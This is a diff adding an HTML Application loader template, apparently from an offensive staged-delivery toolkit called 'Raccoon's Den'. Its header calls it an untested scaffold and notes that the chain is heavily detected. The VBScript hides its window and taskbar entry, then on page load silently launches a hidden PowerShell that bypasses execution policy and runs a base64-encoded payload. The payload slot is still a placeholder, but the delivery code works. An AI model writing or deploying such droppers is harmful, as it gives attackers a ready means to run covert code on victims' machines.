@@ -1,0 +1,34 @@
+<!--
+  hta.html — Mode-3 loader template (Raccoon's Den, REST-GAP SCAFFOLD).
+
+  HONEST STATUS: this .hta hands off to ps1.ps1, which loads the flat stub.bin
+  from stub-src/shellcode/. That .bin cannot be built on the dev host and its
+  loader stages are TODO. This is an UNTESTED reference scaffold. The working
+  staged-delivery path is Mode 2 (cmd/stub, pure Go). See README.md.
+
+  mshta spawning powershell is one of the loudest, best-signatured delivery
+  chains there is (see detection/sigma/). Provided for blueprint completeness.
+-->
+<html>
+<head>
+<HTA:APPLICATION ID="rd" WINDOWURL="about:blank" SHOWINTASKBAR="no" SINGLEINSTANCE="yes" SYSMENU="no" CAPTION="no" BORDER="none" />
+<script language="VBScript">
+Sub Window_OnLoad
+    ' REST-GAP: __RD_PS1_B64__ is a placeholder for the base64 of a packed
+    ' ps1.ps1. An unpacked template leaves it unset and does nothing.
+    Dim ps
+    ps = "__RD_PS1_B64__"
+    If ps = "__RD_PS1_B64__" Then
+        window.close
+        Exit Sub
+    End If
+
+    Dim cmd
+    cmd = "powershell -nop -w hidden -ep bypass -enc " & ps
+    CreateObject("WScript.Shell").Run cmd, 0, False
+    window.close
+End Sub
+</script>
+</head>
+<body></body>
+</html>
